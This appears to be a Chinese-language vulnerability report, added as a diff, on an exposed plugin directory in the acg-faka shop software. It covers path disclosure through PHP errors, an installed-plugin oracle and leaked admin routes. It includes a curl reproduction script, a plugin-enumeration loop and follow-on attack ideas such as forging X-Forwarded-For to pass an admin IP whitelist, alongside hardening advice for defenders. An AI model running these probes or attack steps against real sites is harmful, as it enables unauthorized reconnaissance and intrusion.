@@ -1,0 +1,161 @@
+# acg-faka /app/Plugin/** 整目录暴露：Info.php 执行泄露路径 + 插件清单预言机 + Submit.js 直读
+
+（本条由「Entrance 单插件 Info.php 路径泄露」扩展而来，覆盖 app/Plugin/** 整面。）
+
+## 一、结论
+
+匿名 GET `https://TARGET/app/Plugin/Entrance/Config/Info.php` 返回 HTTP 200，
+PHP 未捕获 Error 把完整物理路径打到页面：
+
+```
+<br />
+<b>Fatal error</b>:  Uncaught Error: Class &quot;App\Consts\Plugin&quot; not found in /www/wwwroot/<site>/app/Plugin/Entrance/Config/Info.php:7
+Stack trace:
+#0 {main}
+  thrown in <b>/www/wwwroot/<site>/app/Plugin/Entrance/Config/Info.php</b> on line <b>7</b><br />
+```
+
+响应头（实测）：
+
+```
+HTTP/2 200
+server: nginx
+content-type: text/html; charset=UTF-8
+vary: Accept-Encoding
+strict-transport-security: max-age=31536000
+```
+
+根因：webroot 指向仓库根，且 nginx 未应用官方 `docker/nginx.conf` 里的
+`^/(config|kernel|runtime|vendor|encryption|tests|docker)` 一类拦截规则，
+`app/` 下的 .php 与前端资源全部按静态路径处理 —— .php 交给 php-fpm 执行、其它文件原样直出。
+
+### 由此得到三类原语
+
+| # | 原语 | 请求 | 判据 |
+|---|------|------|------|
+| A | 绝对路径泄露（PHP 执行入口） | `GET /app/Plugin/<Name>/Config/Info.php` | 200 + `<b>Fatal error</b>` + 物理路径 + 行号 |
+| B | **已安装插件清单预言机** | 同上，换 `<Name>` 批量跑 | 200/280~290B = 已安装；站点软 404（本目标 13581B）= 未安装 |
+| C | 配置字段结构 + 内部路由泄露 | `GET /app/Plugin/<Name>/Config/Submit.js` | 200 + 大体积 JS，含 `name: "..."` 字段名与 `url: '...'` 内部接口 |
+
+## 二、实测记录（target: 单实例 acg-faka 3.8.6，nginx + php-fpm）
+
+### A. 路径泄露
+
+```
+GET /app/Plugin/Entrance/Config/Info.php        -> 200  280B  ... /www/wwwroot/<site>/app/Plugin/Entrance/Config/Info.php:7
+GET /app/Plugin/ContactVerify/Config/Info.php   -> 200  290B  同构（插件版本 1.0.21）
+GET /app/Plugin/ThreadManager/Config/Info.php   -> 200  290B  同构
+GET /app/Plugin/Epay/Config/Info.php            -> 404  13581B（= 站点软 404）
+```
+
+### B. 插件清单枚举
+
+用同一预言机跑 33 个候选插件名（Epay / Codepay / Zpay / Alipay / Wechat / ... 等），
+全部落在 13581B 软 404 → 判定未安装；上面 3 个 200 → 判定已安装。
+结论是被测站点在跑 Entrance / ContactVerify / ThreadManager 三个插件，
+这是后续找插件自身漏洞（版本、路由、控制器）的精确靶点清单。
+
+### C. Submit.js 静态直读
+
+```
+GET /app/Plugin/TranslationBot/Config/Submit.js -> 200  Content-Length: 21786
+```
+
+正文是插件配置表单的前端脚本，可提取：
+
+- 配置字段名（即该插件的全部配置项，含密钥类字段）
+  `ai_api` / `ai_key` / `ai_provider` / `ai_model` / `rich_model` / `concurrency` / `batch_size`
+- 后台内部路由
+  `/plugin/TranslationBot/admin/models`
+  `/plugin/TranslationBot/admin/health`
+  `/admin/api/plugin/setConfig`
+
+即便没有前台入口暴露这些路由，它们现在也成了后台未授权/越权探测的首选路径。
+
+### D. 边界：值本身读不到
+
+```
+GET /app/Plugin/TranslationBot/Config/Config.php     -> 200  Content-Length: 0   （PHP 执行，无输出）
+GET /app/Plugin/TranslationBot/Config/Config.php.bak -> 404  13581B             （备份不存在）
+```
+
+所以本条泄露止于「结构 / 路径 / 清单」，不是密钥明文。
+不要把 `ai_key` 这个字段名当成密钥泄露写进报告。
+
+## 三、复现步骤
+
+### 前置
+- 目标为 acg-faka（异次元发卡）系；webroot 指向仓库根（不是只暴露 public/）。
+- nginx 未对 `/app/` 做整目录 deny。典型组合是「目录 403（autoindex off）、具体文件 200」。
+
+### 步骤
+
+```bash
+T=https://TARGET
+
+# 0. 指纹：Cookie ACG-SHOP、/user/api/<C>/<action> 驼峰路由、拦截页「安全校验失败」
+curl -sk -D- -o /dev/null "$T/"
+
+# 1. 取一次软 404 基线（后面所有判否都靠它）
+curl -sk -o /dev/null -w "soft404 %{http_code} %{size_download}\n" "$T/app/Plugin/__nope__/Config/Info.php"
+
+# 2. 单点确认路径泄露
+curl -sk -D- "$T/app/Plugin/Entrance/Config/Info.php"
+
+# 3. 目录真实存在（403 而非软 404）
+curl -sk -o /dev/null -w "dir %{http_code} %{size_download}\n" "$T/app/Plugin/Entrance/Config/"
+
+# 4. 插件清单枚举
+for p in Entrance ContactVerify ThreadManager Epay Codepay Zpay TranslationBot; do
+  curl -sk -o /dev/null -w "$p %{http_code} %{size_download}\n" "$T/app/Plugin/$p/Config/Info.php"
+done
+
+# 5. 配置结构直读
+curl -sk "$T/app/Plugin/TranslationBot/Config/Submit.js" -o submit.js
+grep -oE 'name: "[^"]+"|url: ["'"'"'][^"'"'"'"]+' submit.js
+
+# 6. 边界确认
+curl -sk -o /dev/null -w "cfg %{http_code} %{size_download}\n" "$T/app/Plugin/TranslationBot/Config/Config.php"
+```
+
+### 判据（A 类必须同时满足）
+| # | 判据 | 说明 |
+|---|------|------|
+| a | HTTP 200 + `text/html; charset=UTF-8` | 文件被 PHP 执行，不是静态下载 |
+| b | 正文含 `Fatal error` / `Uncaught Error` 且含确切物理路径与行号 | 真实路径泄露 |
+| c | 与站点软 404 页字节数明显不同（本目标 13581B） | 排除「假回显」 |
+
+B 类判据：`size_download` 等于软 404 基线 → 未安装；200 + 280~290B 量级 → 已安装。
+C 类判据：200 + `application/javascript`（或 text/javascript）+ 正文含 `name:` / `url:` 结构。
+
+## 四、负面结论（别浪费时间的地方）
+
+- `Config.php` 被 PHP 执行且 **0 字节**输出 → 只证存在，不证内容。
+- 备份/临时文件一律不存在：`Config.php.bak`、`.swp`、`.old`、`.orig`、`.save`、`.php~`、
+  `Config.php.json`、`plugin.json`、`config.json`、`README.md`、`Info.json` 等 13 种变体
+  全部返回站点软 404。**不要指望备份文件读配置**。
+- 同插件下 `Controller/Admin.php`、`Controller/Entrance.php`、`Route.php`、`Service/Entrance.php`、
+  `View/*.php` 全部软 404 —— 目录内只有 `Info.php`（和 `Submit.js` 这类静态资源）能被直接请求到。
+- `/app/Plugin/<Name>/View/` → 403 nginx（autoindex off），无列目录、无目录索引泄漏插件名。
+- 后台路径字典（admin / admincp / houtai / guanli / entrance / acgfaka / 站点名+888 等 60+ 词）
+  一律同一张软 404 —— 入口地址无法靠字典猜出。
+- 例外：`/app/View/Admin/Authentication/Login.html` 这类模板会被当静态文件直出（见同族条目
+  `acg-faka-view-smarty-template-static-expose`），与 `app/Plugin/` 是同一条加固缺失的两个面。
+
+## 五、后续利用方向
+
+1. 绝对路径 → 拿到任意文件读/日志写入原语后，可直接落到 `/www/wwwroot/<site>/` 定位站点根。
+2. `Config.php` 是「入口地址 + 白名单 IP」的唯一落点 → 一旦能读该文件，即可直连后台并伪造
+   `X-Forwarded-For` 命中白名单。
+3. B 类清单 → 圈出「在跑哪些插件 + 版本」，逐个查公开 CVE / 逐条审计该插件的控制器与路由。
+4. C 类路由 → 直接对 `/plugin/<Name>/admin/*`、`/admin/api/plugin/*` 做未授权与越权探测，
+   这些都是不写在文档里的内部接口。
+5. 插件 `View/` 与 `app/View/**` 的模板直出往往是下一个「变量未初始化 / 模板表达式」面。
+
+## 六、修复建议（给防守方）
+
+- nginx 对 `/app/` 增加 `location ^~ /app/ { deny all; }`（至少 deny `*/Config/`、`*/View/` 下非入口文件），
+  插件入口只放行框架路由所需的具体路径。
+- 生产环境 `display_errors=Off`、`log_errors=On`，统一异常处理器。
+- 拦截页不要回显任何服务端路径与配置文件名，只给 Request ID。
+- Entrance 入口地址/白名单、插件密钥类配置移出 web 根（runtime/ 或 env）。
